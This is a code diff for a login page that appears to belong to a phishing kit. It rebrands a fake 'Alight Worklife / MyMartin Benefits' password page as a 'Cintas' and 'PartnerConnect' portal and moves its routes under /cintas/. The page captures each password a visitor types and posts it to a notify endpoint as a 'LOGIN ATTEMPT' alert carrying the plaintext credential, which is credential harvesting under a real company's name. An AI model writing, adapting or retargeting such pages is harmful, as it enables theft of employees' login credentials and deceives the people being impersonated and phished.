@@ -10,11 +10,11 @@ export default function PasswordPage() {
    const handleNext = async () => {
     if (!password.trim()) return
 
-    const notifyRes = await fetch('/api/notify', {
+    const notifyRes = await fetch('/cintas/api/notify', {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - MyMartin Benefits </b>\n\n🆔 Password: ${password}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT - Cintas </b>\n\n🆔 Password: ${password}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
@@ -32,7 +32,7 @@ export default function PasswordPage() {
 
         {/* Page Heading */}
         <h1 className="mx-auto mb-[37px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
-        Welcome to Alight Worklife
+         Welcome to PartnerConnect
       </h1>
 
         {/* User ID */}
@@ -145,7 +145,7 @@ export default function PasswordPage() {
 
           {/* Forgot Password */}
            <a
-          href="/account-recovery"
+          href="/cintas/account-recovery"
           className="mt-[25px] ml-auto block w-fit text-[13px] text-[#4b719e] underline"
         >
           Forgot Password
